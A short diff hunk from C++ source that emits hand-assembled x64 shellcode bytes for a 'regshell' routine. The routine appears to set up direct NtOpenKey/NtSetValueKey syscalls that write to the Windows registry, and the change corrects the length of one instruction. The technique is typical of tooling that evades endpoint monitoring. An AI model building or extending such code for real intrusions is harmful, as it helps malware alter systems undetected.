@@ -57,7 +57,7 @@ inline std::vector<uint8_t> regshell_code(uint32_t ssnOpenKey, uint32_t ssnSetVa
     e("\x66\x89\x44\x24\x62", 5);          // mov [rsp+0x62], ax (US.Max)
     // ---- OBJECT_ATTRIBUTES @ [rsp+0x30]
     e("\xC7\x44\x24\x30\x30\x00\x00\x00", 8);        // OA.Length = 48
-    e("\x48\xC7\x44\x24\x38\x00\x00\x00\x00", 8);  // OA.RootDirectory = NULL
+    e("\x48\xC7\x44\x24\x38\x00\x00\x00\x00", 9);  // OA.RootDirectory = NULL (9 bayt!)
     e("\x48\x8D\x44\x24\x60", 5);                    // lea rax, [rsp+0x60] (US)
     e("\x48\x89\x44\x24\x40", 5);                    // mov [rsp+0x40], rax (OA.ObjectName)
     e("\xC7\x44\x24\x48\x40\x00\x00\x00", 8);       // OA.Attributes = OBJ_CASE_INSENSITIVE
